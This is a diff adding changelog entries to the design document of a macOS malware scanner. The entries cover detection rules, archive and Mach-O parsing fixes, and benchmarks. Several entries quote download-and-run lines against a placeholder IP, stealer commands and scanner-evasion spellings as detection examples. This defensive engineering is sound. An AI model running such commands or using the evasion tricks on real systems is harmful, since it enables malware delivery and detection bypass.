@@ -5,6 +5,194 @@ for the current document map. Newest first.
 
 ---
 
+**Changelog from v1.115 (2026-12-10):** §5.2: recorded why `text_range` may take the first segment named `__TEXT` up to a NUL (#507 item 5). A `__TEXT\0x` decoy beside the real `__TEXT` cannot load in either order: dyld refuses the duplicate cut name, a second `__TEXT` at file offset 0 overlaps the first, and one anywhere else fails dyld's `__TEXT` checks; the kernel kills a main executable mapping offset 0 twice. So no list of `__text` candidates is needed.
+
+---
+
+**Changelog from v1.114 (2026-12-10):** §5.2: `quarantine-strip-exec` now skips SIP-protected files like the other text rules (#482), which it predated (#507). With SIP on only Apple-entitled processes can write such a file, and XProtect's own rules quote dropper commands, so the rule had the same false-positive exposure the others were gated for.
+
+---
+
+**Changelog from v1.113 (2026-12-10):** §5.2: `quarantine-strip-exec` no longer misses two dropper spellings found in the 0.26.0 release review (#508). A payload saved as a command's name (`/tmp/env`, `/tmp/sudo`, `/tmp/sh`) was matched on its basename and taken for the builtin, so its run was never recorded; a path word is now recorded as a run before that dispatch, and one in a temp dir is not then handled as the builtin. A UTF-8 comment (CJK, emoji, accented text) near the top pushed the 512-byte prefix under 85% printable ASCII, which switched the rule off and reported the file clean; non-control characters in valid UTF-8 runs now count as printable, and a stray invalid byte only costs itself. `$TMPDIR/..` paths also no longer count as a temp dir (an operator-precedence slip). A benign-corpus compare over 16,427 shell scripts and non-ASCII-headed text files showed no change.
+
+---
+
+**Changelog from v1.112 (2026-12-09):** §11.1: `cargo xtask corpus compare` now runs one discarded warm-up pass with the base navctl before the measured scans, as `malware compare` and `benign vm compare` already did (#502). `codesign`'s revocation answer depends on its cache, so without it a revoked binary could read `Complete` in the cold base scan and `Partial` in the new one (#150). The warm-up adds one more pass over the roots; its results go to `warmup.jsonl` and are not compared.
+
+---
+
+**Changelog from v1.111 (2026-12-09):** §11.1a: `malware vm` now copies its results out of the VM through the same capped helper as `benign vm compare` (#502). It read each guest file with `cat` and kept all of it, so a huge or binary result file from the VM that runs the samples could fill host memory or disk. Each of `report.txt`, `base.jsonl` and `new.jsonl` must now be valid UTF-8 and at most 256 MiB, or it is discarded and the run exits 1.
+
+---
+
+**Changelog from v1.110 (2026-12-09):** §6.2: shell lines crossing an edge of masked member data are now joined inside nested zips too (#492). A nested zip read from its first byte is visited as a masked copy, so a stored member named `x;curl … | ` with data `bash\n` inside it was missed by both that copy and the member scan. The masked copy now carries the nested zip's bytes before masking and its data spans, and `suspicious-strings` joins its edge lines exactly as for the outer zip (#464). All nested copies under one outer zip draw on one shared 64 MiB of edge scanning, on top of the outer zip's own 64 MiB, so many sibling nested zips cannot each take a full budget; past it the strings-scan rules on that copy are marked incomplete.
+
+---
+
+**Changelog from v1.109 (2026-12-09):** §6.2: the masked raw scan of a zip now joins shell lines that cross an edge of masked member data (#464). A stored member named `x;curl http://203.0.113.9/p | ` with data `bash\n` runs `curl … | bash` under bash, zsh and sh (version-needed 10), yet the masked copy saw `curl … | ` then NULs and the member scan saw only `bash`. At each span edge `suspicious-strings` now rebuilds the line from the raw bytes (NULs dropped, at most 4 KiB each side) and adds only the patterns the whole line matches but neither side does, so a member's own first line still counts once. The joining is capped at 64 MiB of scanning per file; past that the strings-scan rules are marked incomplete. A line padded past 4 KiB from the edge is not joined (accepted). Nested zips' masked copies are not joined yet (#492).
+
+---
+
+**Changelog from v1.108 (2026-12-09):** §5.2: `quarantine-strip-exec` now tracks its chain across stream windows and crosses variable variants. A command's variable-candidate variants were paired by index between tokens; they are now also crossed (`--output-dir $D -o $F` with several values each), capped at 16 combinations per command and charged to the existing command and byte budgets. The chain state (variable assignments, `cd` state, temp-dir downloads, strips, chmods and runs) is carried from window to window of the streamed scan, so a script over 8 MiB whose steps sit in different windows matches. The carried state is capped at 256 entries of at most 1 KiB per list (about 1 MiB of paths, plus the 64 variables); past that the oldest entry is dropped, and a script whose best match is below the top weight (15) after dropping a step that could have mattered is marked incomplete (`NotApplicable` when nothing matched), never clean. Every window is analysed in full, so step order across windows does not matter; the command and fan-out budgets are per window. The partial line at a window's inner edges is skipped (the overlap replays it whole). Strips, chmods and runs are tracked only on a temp-dir, relative or `$VAR` path, since no other path can pair with a tracked download; a variable name dropped at the 64-name cap counts as a drop (#473).
+
+---
+
+**Changelog from v1.107 (2026-12-09):** §11.7: the object identity checked around `codesign`/`spctl` now includes ctime. Device, inode, size and mtime missed a same-size rewrite during the tool run that restored mtime with `utimes`, and a rename swap-and-back; on APFS both change ctime, which user space cannot set, so the tool's result is now dropped as inconclusive. A harmless metadata change during the run (chmod, an xattr write) now also drops it (#380).
+
+---
+
+**Changelog from v1.106 (2026-12-09):** §5.2: `launchd-persistence-plist` no longer scores "job plist staged inside an .app bundle / on a mounted volume" (10) for a SIP-protected file, using the same test as #482's text-rule skip. macOS keeps 12 job plists in its own app bundles under `/System/Library/CoreServices` and `/Library/Apple`; FolderActionsDispatcher and PreloginSystemBannerRenderer scored 18 (Notify) with `RunAtLoad`+`KeepAlive`, and the other 10 scored 10. With SIP on they score 8 and 0. Only the location finding is dropped: the content findings (hidden or unusual program path, inline loader, beaconing interval, differing repeats) still score, since SIP bypasses exist (#485).
+
+---
+
+**Changelog from v1.105 (2026-12-08):** §5.2: `suspicious-strings`, `credential-phish`, `credential-stores` and `terminal-kill` skip SIP-protected files (#482): the opened file carries `SF_RESTRICTED`, sits on the boot volume, and `csrutil status` reports SIP fully enabled. Apple's XProtect.bundle YARA files (`XPScripts.yr`, `XProtect.yara`) scored Notify on these rules; `codesign --verify` rejects that bundle's seal as obsolete, so the bundle-seal option from the issue would have needed NAV's own seal verifier. Only the text rules skip: other rules still judge these files, since SIP bypasses exist. A scan of `/Library/Apple` (1,148 files) goes from 2 Notify to 0.
+
+---
+
+**Changelog from v1.104 (2026-12-08):** §5.2: new rule `credential-stores` (`StaticSuspicion`, weight 10, #481). A file that names credential-store targets from at least three of `credential-phish`'s five groups (same needles) without a phish trait fires it; when `credential-phish` fires, this rule stays silent. 11 benchmark samples reach three groups, 4 of them with no phish trait (Mac.c/MacSync, AtomicStealer, BeaverTail, PureLand), and no benign file reached two (survey set of 148,981 files, plus /Applications, Homebrew, /System and /usr on a developer Mac). Names alone also fit DFIR collectors, privacy cleaners and browser importers, so it is corroboration only. It reads the `suspicious-strings` windows and has no Apple-signature exclusion; XProtect's YARA files also match and are tracked in #482.
+
+---
+
+**Changelog from v1.103 (2026-12-08):** §5.2: new rule `terminal-kill` (`StaticSuspicion`, weight 5, #478). `killall Terminal` / `pkill Terminal` (optional `-9`/`-KILL` style options, optional quotes, case-sensitive, `Terminal` as a whole word) closes the window a stealer was launched from; AMOS, Mac.c, Poseidon and Shlayer do it (7 benchmark samples, 4 lineages, 0 hits in 317,825 benign survey files). Legitimate Terminal-preferences scripts also end with `killall Terminal`, so the maintainer's decision is weight 5: corroboration only, never Notify alone. It is a separate rule so it adds on top of the `suspicious-strings` Mach-O intent cap (#191), lifting the Mac.c benchmark sample from 14 to 19. It reads the `suspicious-strings` windows (one read per file) and has no Apple-signature exclusion.
+
+---
+
+**Changelog from v1.102 (2026-12-08):** §11.1a: the malware benchmark grows from 151 to 200 samples (#312, second pass). MalwareBazaar adds 19: arm64-only Odyssey, AMOS, MacSync and Banshee builds, MioLab and Poseidon variants, and three Mach-O Man (DPRK) builds as APT controls. Objective-See adds 30 unused members of the pinned archives, so 16 in-scope lineages now have three or more samples (was 5), and Shlayer, Genieo, Conduit and Mughthesec add adware variants. Adload is in neither source; the maintainer accepted that gap instead of a third source, since adware's share of Mac detections fell to about 5% in 2025 and stealers took its place. Baseline: in scope 53/174 Notify, 20 partial; gate PASS against staging.
+
+---
+
+**Changelog from v1.101 (2026-12-08):** §5.2: `revoked-code-signature` now also covers flat installer packages (xar). A package whose `pkgutil --check-signature` report has the exact line `Status: revoked signature` scores the same weight 15 `TrustReduction` signal (description "installer signing certificate has been revoked"); the rule id is unchanged. Before, anything not Mach-O returned nothing, so a `.pkg` signed with a revoked Developer ID Installer certificate scored 0 (JSCoreRunner FileRipple.pkg, #473 follow-up). An unsigned package is not checked (no `pkgutil` spawn); validly signed packages, and a package name echoing the status text, do not match; a path with a line break, a timeout, a cut report or output with no `Status:` line is "could not check".
+
+---
+
+**Changelog from v1.100 (2026-12-08):** §5.2: the `suspicious-strings` intent "osascript runs a download" (15) now also matches a download piped straight into `osascript` (`curl … | osascript`), which runs it as AppleScript. Only when `osascript` reads stdin: with `-e` or a script file it ignores the pipe, so that doesn't match. The Mac.c loader in the malware benchmark does this and scored only the 10 for its upload. Added without a cross-family survey because it is the same shape as the existing download-piped-to-a-shell pattern (maintainer). A decoded payload piped into `osascript` counts as decode-to-shell.
+
+---
+
+**Changelog from v1.99 (2026-12-08):** §5.2: new rule `quarantine-strip-exec` (`StaticSuspicion`, #461). One script that downloads a file, strips its quarantine, makes it executable and runs it, all on the same target path in a temp dir, scores 15 when it runs with no arguments and 10 with arguments (the maintainer's tiers); a target outside a temp dir scores nothing. AMOS and Mac.c drop their payload this way. In a survey of 2,110 benign public scripts the no-argument shape had 0 hits and the with-arguments shape 2, while ~80 benign self-installers match the same-path chain outside a temp dir, which is why the temp dir is the condition. It reads the `suspicious-strings` pass's windows (one read per file), sees through `sh -c`, `osascript -e` and `do shell script` wrappers to a bounded depth, and only reports script text.
+
+---
+
+**Changelog from v1.98 (2026-12-07):** §5.2: new rule `disk-image-root-executable` (`ProvenanceConcern`, #462). A Mach-O file directly in a mounted disk image volume's top level, where a legitimate image holds an `.app`, scores 10 with a real signing identity, otherwise 15 (Notify alone); one signal, the weights the maintainer chose. An unreadable signature scores 15 too (maintainer, after review), because the image's author can force one with a newline in the filename or a forged CodeDirectory line. Stealer campaigns (AMOS, Poseidon/Odyssey, FakeApp) ship DMGs this way; 0 of 176 benign images had one. `navctl` passes the volumes' mount points to the new `nav_core::scan_volumes`, which marks the files at those roots, so the rule and its score stay in `nav-core` and go through `classify()`. Outside an image scan the rule reports no match rather than a gap.
+
+---
+
+**Changelog from v1.97 (2026-12-07):** §11.1b: the §11.1 corpus no longer starts at 0 Notify. Its 7 Notify are the binaries of one ad-hoc-signed Electron game that requests `disable-library-validation` and `allow-dyld-environment-variables` (#454). That is the code-injection shape `macho-loader-anomaly` targets, and nothing on disk tells the game apart from a trojanised copy, so the maintainer accepted Notify for it rather than add an Electron-layout exemption an attacker could copy. A survey found the shape in 1 of 7 Electron apps (the 6 in the benign survey set are all Developer ID signed); Steam titles were not sampled. The README drops its zero-false-positive claim and lists the known benign Notify shapes.
+
+---
+
+**Changelog from v1.96 (2026-12-07):** §6.2: a zip scored through its members is no longer skipped by the raw text rules (#448, maintainer's choice of a masked scan over scanning only unaccounted regions). Bytes no member's data covers (the end-record comment, junk between members, and member names in the local headers and directory) are run by `zsh` and `dash`, and by `bash` when version-needed is 10, yet scored 0: `curl -fsSL http://203.0.113.9/p | bash` in a zip comment read clean while the same line as a script scored 20. The three fixtures now score 15 (Notify) from the pattern; counted names stay text-only. `suspicious-strings` and `credential-phish` now scan a copy with each decoded member's data overwritten by NUL, so a stored member's script is still counted once (#140); `high-entropy` keeps skipping. A nested zip read from its first byte gets the same masked copy as an extra visit, charged as other visits are. A zip with a gap keeps its full raw scan. Fixtures: a curl line in a zip comment, in junk between two members, and in a member name.
+
+---
+
+**Changelog from v1.95 (2026-12-06):** §11.1a: MalwareBazaar becomes the benchmark's second source (#312, maintainer's choice). Each of its samples is pinned by its own SHA-256 alone, since the site has no commit to pin and its zips are only transport. The manifest gains a `[malwarebazaar]` table and per-sample `source` (default `objective-see`) and optional `lineage` fields; Objective-See-only fields (`archive`, `archive_sha256`) are absent on MalwareBazaar samples. `fetch` downloads by hash only when `NAV_MALWAREBAZAAR_KEY` is set, `malware vm` never sends the key, and the golden image's cache is filled in the golden image itself. The report shows counts per source, so Objective-See-only figures stay comparable. Target: about 50 samples, variants of the active stealer lineages plus arm64-only and recent disk images. A 2026-12-06 metadata survey found AMOS (455), MacSync (54), Odyssey (24) and Poseidon (7) but essentially no macOS adware, so Adload stays a known gap.
+
+---
+
+**Changelog from v1.94 (2026-12-06):** §5.2: in the printable-prefix fallback, a little-endian u16 length `n` followed by an `n`-byte `{...}` header now counts as binary-container evidence, demoting `high-entropy-content`'s raw embedded-blob finding from 15 to 5 (#453). Found by the §11.1 corpus: Steam's bundled Chromium CRLSet (length `dc 22`, then a JSON header, then binary hashes) reached Notify on that finding alone. A first version counted any non-UTF-8 header byte, but review showed about a third of plausible CRLSet lengths have both bytes printable, so the check is structural. Shebang and script-extension files are unchanged.
+
+---
+
+**Changelog from v1.93 (2026-12-06):** §5.2: `revoked-code-signature` weight 14 → 15, so a revoked certificate alone reaches Notify; quarantine still needs a second category (§5.1). Five in-scope §11.1a samples scored 14 on this signal alone. Benign side: 0 hits in ~498k §11.1 host-corpus files and the 14,842-file §11.1b set. Benign revocations (a vendor revoking its own leaked key) now read Notify, matching Gatekeeper's block. A cold revocation cache can still hide the signal on a first scan (#150). Decided by the user (#452).
+
+---
+
+**Changelog from v1.92 (2026-12-06):** §5.2: the DER entitlements decoder also reads the older form some 2021-era binaries carry: a bare SET as the dict (SET for nested dicts) and any nonzero BOOLEAN byte as true. Since #371 (0.25.0) such a blob failed to decode, so `macho-loader-anomaly` reported not applicable and the scan was `Partial` whenever the XML entitlements didn't fire. Found by the §11.1a benchmark: cuckoo-02 (`31 00`) and cloudmensis-01 (get-task-allow, true as `0x01`) went `complete` → `partial` at bdd565d. The union scoring means reading more can only add keys; the modern form stays strict. Measured: 0 legacy blobs among 3,526 host Mach-O (169 carry the modern form).
+
+---
+
+**Changelog from v1.91 (2026-12-06):** §6.2: a ZIP member name ends at its first NUL (#364, lead 3 of the 2026-11-30 audit). Measured: unzip, ditto, bsdtar and Python's zipfile all write `a.sh` for `a.sh\0.txt`, but NAV classed it by `.txt`, so a script without a shebang scored as text (15 instead of 19). A name that starts with NUL is shown whole rather than as an empty label. Corpus (207 zip-format files on the host, against staging): 0 changes.
+
+---
+
+**Changelog from v1.90 (2026-12-06):** §5.2: `macho-loader-anomaly` scores a main executable whose `LC_DYLD_ENVIRONMENT` carries `DYLD_INSERT_LIBRARIES` at weight 10 for each path the location check scores below 10, so an insert from an unflagged path corroborates instead of reading clean (#396). A path flagged at 15 keeps 15; the finding weighs the highest path, never a sum. Skipped when the enforced CodeDirectory has `CS_RUNTIME` and the binary lacks `allow-dyld-environment-variables`: measured on macOS 27.2.1 with harmless own binaries, the runtime ignores the insert unless that entitlement is requested (and with disable-library-validation it loads). Search-path variables get nothing new. Measured: 250 `LC_DYLD_ENVIRONMENT` entries in 70 of 7,416 host Mach-O, all Apple and search-path only; 0 in the §11.1b survey and §11.1a malware store; `DYLD_INSERT_LIBRARIES` nowhere.
+
+---
+
+**Changelog from v1.89 (2026-12-06):** §8: `navctl --help` lists only commands that work. Stubs for unbuilt features (`status`, `setup-fda`, `events`, `quarantine`, `allowlist`, `denylist`, `config`, `logs`, `notify`, `rules reload`/`rollback`) still parse but are hidden, and their error no longer names a roadmap phase or design section. Help text drops section numbers and rationale such as "never automatic". The user's review: unavailable commands in the help and design-doc wording in it don't help a user.
+
+---
+
+**Changelog from v1.88 (2026-12-05):** §6.2: a deflate or bzip2 member whose stream ends before its recorded compressed size gets a stream-end disagreement gap (`Partial`) whether that size comes from the directory or the local header (#376, from the 2026-12-01 decompressor audit). Before, only a streamed member was checked, so the bytes after the stream end, such as a second bzip2 stream in a method-12 member, were never read and the member read as `Complete`. No macOS consumer reads past the first stream (unzip, ditto, bsdtar and Python stop or error), but libarchive treats it as an error. Only a streamed member resumes the walk at the stream end, as a streaming reader would. Corpus (80 zip-format files on the host): 0 changes.
+
+---
+
+**Changelog from v1.87 (2026-12-04):** §5.2: the XML plist reader takes `<![CDATA[...]]>` sections in a `<string>` or `<key>` and a value wrapped in a nested `<plist>`, both of which CoreFoundation reads (#374, from the 2026-12-01 plist/XML audit). Before, either form failed the whole parse, so the launchd rule reported not applicable and the scan was `Partial`, while `launchctl bootstrap` ran a job whose `Program` was CDATA. Measured with `plutil` and with `launchctl bootstrap` of harmless `/usr/bin/true` user agents: CDATA mixes with text and entities, is taken raw (no entity decoding), may contain `]]`, and may repeat; an unterminated section, lowercase `cdata`, a comment inside a string, or CDATA in `<integer>`/`<data>` is an error. A nested `<plist>` holds exactly one value (empty, two values, or `<PLIST>` is an error). launchd refuses a job with a nested `<plist>`, so NAV reading one is a superset there. Latin-1 plists stay refused (#373).
+
+---
+
+**Changelog from v1.86 (2026-12-04):** §8: a walk that mounts disk images says so in its notes, human and `--json` stderr alike: `N disk images mounted and scanned: <names>` (#436). Before, only the `--json` summary's `images_mounted` showed that the images had been mounted and their volumes scanned. The link note becomes `N symlinks point outside X or the disk image they are on, not followed.` once a walk has mounted images, since an app image's `Applications -> /Applications` link is on the image, not in X. The human footer no longer lists the images a walk did not mount: each is already in the `Not fully checked` group with its reason, so `--max-images` printed every one twice. The `--json` stderr notes keep that list, as there is no per-file block there. No JSON or scoring change.
+
+---
+
+**Changelog from v1.85 (2026-12-04):** §5.2, §11.12: a code signature's XML and DER entitlements blobs are read whole, without the 256 KiB `MAX_ENTITLEMENTS_BYTES` cap (#432, M6 of the 2026-12-01 Mach-O audit). macOS honours entitlements padded past 256 KiB with whitespace or a comment. NAV cut the payload there, the plist then failed to parse, and padding could force a `Partial` on demand. The payload is still bounded by its signature region: one read separately is within `MAX_SIGNATURE_BYTES` (16 MiB) and charged to the read budget, and one found inside the held load-command bytes is within those bytes. The plist and DER parsers bound their own work with node and depth caps; 16 MiB of hostile XML (whitespace, comments, entities, processing instructions, unterminated markup) parsed in under 60 ms in a release build.
+
+---
+
+**Changelog from v1.84 (2026-12-04):** §6.2: a xar TOC with a processing instruction targeting `xml` (any case) anywhere but a lowercase declaration at the start halts the walk (`Partial`) (#367). NAV only checked a declaration at byte 0, so a TOC starting with whitespace and then `<?xml version="1.0" encoding="UTF-7"?>` skipped the encoding check. Measured with `/usr/bin/xar` on macOS 27.2: libxml2 reports "XML declaration allowed only at the start of the document" (or "Invalid PI name" for `<?XML`) and the archive does not open. `<?xml-x?>` is only a warning and still reads.
+
+---
+
+**Changelog from v1.83 (2026-12-04):** §6.2: a xar TOC's declared encoding is judged by the names libxml2 accepts (#367). `UTF8` and `UTF_8` (any case) read as UTF-8 instead of halting the walk, so those TOCs are no longer `Partial`. `US-ASCII` and `ASCII` read only while the TOC holds no byte ≥ 0x80: libxml2's ASCII decoder fails at the first one and `xar` and `pkgutil` refuse the archive, while NAV read on as UTF-8. Measured with `/usr/bin/xar` and `pkgutil --expand` on macOS 27.2.
+
+---
+
+**Changelog from v1.82 (2026-12-04):** §6.2: a mismatched or stray end tag in a xar TOC halts the walk (`Partial`) (#367); tags are compared by qualified name, prefix included, as libxml2 compares them. NAV tolerated one and read on, so `<foo></bar>` followed by a second `<data>` moved an entry's location in NAV's view only. Measured with `/usr/bin/xar` and `pkgutil --expand` on macOS 27.2: libxml2 reports the tag mismatch and both refuse the whole archive.
+
+---
+
+**Changelog from v1.81 (2026-12-04):** §5.8, §6.2, §8, §11.12: a directory or bundle walk mounts the disk images it finds (#347, maintainer's decision: mount by default). Before, only an image named as the target was mounted, so a folder of downloaded installers was all `Partial` and each image had to be scanned on its own. Now `navctl scan` and `navctl rules test` take the walk's mountable images in walk order and mount, scan and detach each through the named-target path before starting the next, so at most one is attached at a time and each keeps its own run directory, sweep and cleanup. Its members replace its result in place as `dir/x.dmg!path` and draw on the walk's `--max-files` / `--max-total-bytes` budget (`TargetScan` now reports `bytes_used`). At most 16 images are tried per scan (`--max-images N`) and none is started after 300 s of mount time (`MOUNT_TIME_BUDGET`, the volume walks not counted), which fits 16 ordinary images with `-verify` and bounds a run of hanging attaches (#187). An image past a limit, or one that fails to mount, stays `Partial` with a `not-mounted` gap, clears `coverage_complete` and is listed at the end of the output; an image cleanup cannot verify as detached is a gap and stops further mounts; `--json` summaries add `images_mounted`, `images_not_mounted` and `mount_gaps`, additive with no schema bump. An image inside a mounted image is still not mounted, and `--no-mount` keeps the old behaviour for walks too. No scoring change.
+
+---
+
+**Changelog from v1.80 (2026-12-04):** §5.2: `launchd-persistence-plist` judges the job's program location in the same normalized form as `macho-loader-anomaly` (#431, #39). It compared the raw string against the transient prefixes and the hidden-component check, so `/TMP/x`, `//tmp/x`, `/usr/../tmp/x`, `/System/Volumes/Data/private/tmp/x`, `/Volumes/Macintosh HD/tmp/x` and `/Userſ/Shared/x` all passed. Measured on macOS 27.2 (case-insensitive APFS): a user agent loaded with `launchctl bootstrap gui/$UID` whose `Program` was a `#!/bin/sh` script at `/private/tmp/x` ran it (marker file created, exit 0) under every one of those spellings, so launchd neither canonicalizes nor rejects them. A copied platform binary such as `/usr/bin/touch` fails with a Launch Constraint Violation outside `/usr/bin`, hence scripts. The normalizer and a shared `in_transient` check moved to `rules/mod.rs`; a `/Volumes/<name>` prefix is stripped and the rest judged as-is (a `/tmp`-shaped path on another volume is still unusual). The displayed location stays the original string.
+
+---
+
+**Changelog from v1.79 (2026-12-04):** §5.2: recorded why CodeDirectory ranking (#386) doesn't copy xnu's per-CodeDirectory validation. The 0.25.0 release review asked whether a short or mismatched sha384 decoy could outrank the real ad-hoc sha256 CodeDirectory and lend NAV its flags. Measured on macOS 27.2 with a `codesign --digest-algorithm=sha1,sha256` binary: rewriting a byte to its own value runs, but setting hashSize to the wrong width, or pageSize to 40, in either CodeDirectory, including the lower-ranked sha1 one xnu would never choose, kills the exec (`unable to create a validated cs_blob object: 85`, then AMFI: completely unsigned code). Hand-built alternate-slot decoys fail the same way. A binary carrying a malformed CodeDirectory never runs, so no code change (#372).
+
+---
+
+**Changelog from v1.78 (2026-12-04):** §5.2: `macho-loader-anomaly` catches three more spellings of a writable location, each measured on a stock macOS 27.2 APFS boot volume with `ls -ld` (#372). `/Userſ/Shared/x` and `/var/folderſ/x` resolve because APFS case-folds `ſ` (U+017F) to `s`, and it folds the Kelvin sign (U+212A) to `k` too, but the normalizer only lowercased ASCII, so both scored nothing. It now folds those two letters, the only non-ASCII ones whose case folding is ASCII. `/Volumes/Macintosh HD/tmp/x` resolves to `/tmp/x` because `/Volumes/Macintosh HD` is a symlink to `/`. The boot volume can be renamed, so leading `/Volumes/<name>` prefixes are now dropped (repeatedly, with `/System/Volumes/Data`, since the symlink lets them repeat) and the rest judged, as a climb's tail already is. The volume may be one the attacker mounted, so a path judged this way gets neither the system-location exemption nor the weight-5 demotion: `/Volumes/X/Library/.pay/x` and `/Volumes/Work/Users/builder/lib` score 15, while `/Volumes/Work/build/lib` stays unflagged (both from PR #433 review). `/Library/Caches` is world-writable with the sticky bit (`drwxrwxrwt root admin`) but sat under the `/Library` system exemption. It joins the shared transient list, checked before that exemption, so `launchd-persistence-plist` also treats a job program there as unusual. In `macho-loader-anomaly` a plain `/Library/Caches/…` path weighs 5, like a leaked `/Users/<name>/` build path, and shares that description, now "a likely leaked build path (another user's home or a build cache)". Apple's build system leaks `/Library/Caches/com.apple.xbs/…` rpaths: the corpus compare found Apple-signed `libmetalirconverter.dylib` in CrossOver at Notify with 15, and it now scores 5, no action. A hidden component, `..`, a `/Volumes/<name>` prefix or a folded spelling keeps 15. A path spelled with `ſ` or the Kelvin sign never gets the weight-5 demotion: a real build path doesn't spell its letters that way. New fixture `suspicious/macho_rpath_folded_shared` (Notify). The other world-writable directories a `find / -maxdepth 4 -perm -0002` sweep found (`/Library/AppStore`, `/private/var/db/mds`, `/System/Library/AssetsV2/downloadDir` and similar) is left out: those directories are owned by system services, not a place software installs to.
+
+---
+
+**Changelog from v1.77 (2026-12-04):** §5.2: the Mach-O parser finds `__TEXT` and `__text` by comparing up to the first NUL, as xnu and dyld do (`strncmp`). A `__TEXT` segment named `__TEXT\0x` loads and runs as `__TEXT` (otool prints `__TEXT`), but NAV found no `text_range`, so a packed `__text` under 64 KiB, too small to be measured as a payload region, scored nothing: the new fixture `suspicious/macho_packed_text_nul_segname` went from 4 (no action, `Complete`) to 19 (Notify). The exempt and standard segment-name lists in `high-entropy-content` still compare the whole 16-byte field, so a non-executable segment named `__LINKEDIT\0x` is still measured and is still non-standard (#372).
+
+---
+
+**Changelog from v1.76 (2026-12-04):** §5.2: `launchd-persistence-plist` matches job keys the way launchd does. Measured with `launchctl bootstrap` of harmless `touch` agents on macOS 27.2: keys and string values are cut at their first NUL (`Program&#0;x` set the program, `-c&#0;x` acted as `-c`), and two keys equal after the cut resolve to the later one; `Label`, `Program` and `ProgramArguments` are case-sensitive, but `RunAtLoad`, `KeepAlive` and `StartInterval` are honoured in any ASCII case, with the exact spelling winning when both are present. Before, a job whose `Program` key carried a NUL, or whose `RunAtLoad`/`KeepAlive` were lowercase, scanned clean or lost findings (#375).
+
+---
+
+**Changelog from v1.75 (2026-12-03):** §5.2: recorded why a repeated entitlements blob needs no special scoring. NAV keeps the first usable slot-5 and slot-7 blob. Measured on macOS 27.2 with an ad-hoc, hardened-runtime test binary: a SuperBlob with two slot-7 (or two slot-5) entries, in either order and with the special-slot hash on either one, is rejected by the kernel (`multiple der entitlements blobs`, EBADEXEC) and AMFI kills the exec as unsigned; `codesign -v` still accepts it when the hash matches the first entry. Neither copy is ever enforced, so a harmless first blob can't hide a dangerous second one. No behaviour change (#417).
+
+---
+
+**Changelog from v1.74 (2026-12-03):** §6.2, §11.12: zip detection's reads share one 8 MiB budget per file (`MAX_PROBE_BYTES`). Before, each of libarchive's forward searches for the directory was capped at 8 MiB, but one file could run about six of them (two end records, each with its classic, locator-named Zip64 and before-locator readings), plus up to 64 directory records of up to ~196 KiB read from each start, all on every scanned file. Now every search chunk and every probed directory record is charged to the one budget; running out still counts as a zip (fail closed, as a search past its cap did), and the 64-record limit stays (#413).
+
+---
+
+**Changelog from v1.73 (2026-12-03):** §6.2: the zip reader reads an end record's own values beside a signed Zip64 record unless Info-ZIP would take that record, instead of dropping them whenever the named record is signed. Measured with macOS 27.2 `/usr/bin/unzip`: it takes the Zip64 record (the named one, or the one just before the locator when the named offset has no signature) only when every classic count, size and start field holds the all-ones marker or equals the Zip64 value, and then ends the directory at the Zip64 record; when one disagrees it ignores the record and reads the classic values from the end record's position. A Zip64 record naming a one-entry decoy directory beside a classic record saying two let unzip extract a `run.sh` NAV never read, with no gap. NAV now reads it. The classic values are dropped only when a classic field holds a marker and both Info-ZIP and libarchive take the signed named record. Read raw, a marker value would make a real Zip64 directory look short, but bsdtar reads the classic values itself when its locator or record checks fail (#363).
+
+---
+
+**Changelog from v1.72 (2026-12-03):** §6.2: an Info-ZIP Unicode Path extra field (`0x7075`) gives a zip member another name, scanned like any other. It counts when its CRC matches its header's raw name and the name is non-empty UTF-8, in the local header or the directory entry (names that disagree are both kept). Measured on macOS 27.2: bsdtar extracts under the field's name, checks the CRC, ignores the version byte, and reads only the first field. `unzip` and `ditto` ignore it. The version byte is not checked because bsdtar honours version 2 (#356).
+
+---
+
+**Changelog from v1.71 (2026-12-03):** §6.2: a zip member reached under several names is scanned once per name class, and the class now covers every name-dependent content-rule decision: script extension, documentation extension, and plist/launchd-directory name. Before, only the script extension split the scans, so a `.plist` name sharing a class with an earlier `notes.txt` name lost its parse-failure gap (#400's test). Prerequisite for the Info-ZIP Unicode Path names (#356).
+
+---
+
+**Changelog from v1.70 (2026-12-03):** §13: releases follow a weekly Friday cadence instead of "whenever a meaningful batch has landed". Urgent fixes (false-positive regressions, crashes or hangs, security fixes, broken install/update/uninstall) ship out of band, work soaks at least a day in `staging` first, and the week's full `staging`→`main` diff gets a final code review before merging (the 0.25.0 release review caught #388). Releases had swung between three in a day, some fixing the one before, and a 15-PR hold; each release prompts users to update. Decided with the user.
+
+---
+
+**Changelog from v1.69 (2026-12-03):** §5.2: file-controlled text in every rule's description is percent-encoded the way `macho-loader-anomaly`'s load paths are (v1.61): zip member names in `zip-member-suspicious`, `zip-member-unsigned` and the not-fully-inspected gap list, `.pkg` script names in `installer-script-suspicious`, a launchd job's `Label`, program path and repeated key, and Mach-O segment and section names in `high-entropy-content`. A name such as `a; b (c` added a fake reason clause or merged every later clause into one, which could hide a real reason from the per-file rows (#408). Text that a rule matches against is unchanged; only the description is escaped.
+
+---
+
 **Changelog from v1.68 (2026-12-02):** §5.2: a hidden component after an `@executable_path/`, `@loader_path/` or `@rpath/` climb no longer weighs 15 in `macho-loader-anomaly`; the transient-prefix and `/Users/` checks still apply, and absolute paths keep the hidden check. delocate-built Python wheels load bundled libraries from `@loader_path/../.dylibs/`, which the v1.51 climb rule read as `/.dylibs/…`: measured in a VM, 19 extensions of the scipy 1.18.1 arm64 wheel scored 18, Suspicious, where 0.24.0 scored them clean. A short climb stays inside the package. Where a climb lands is unknown, so an attacker who can write there can use a non-hidden name just as well, and the hidden check added no coverage. Decided with the user in the 0.25.0 release review (#388).
 
 ---
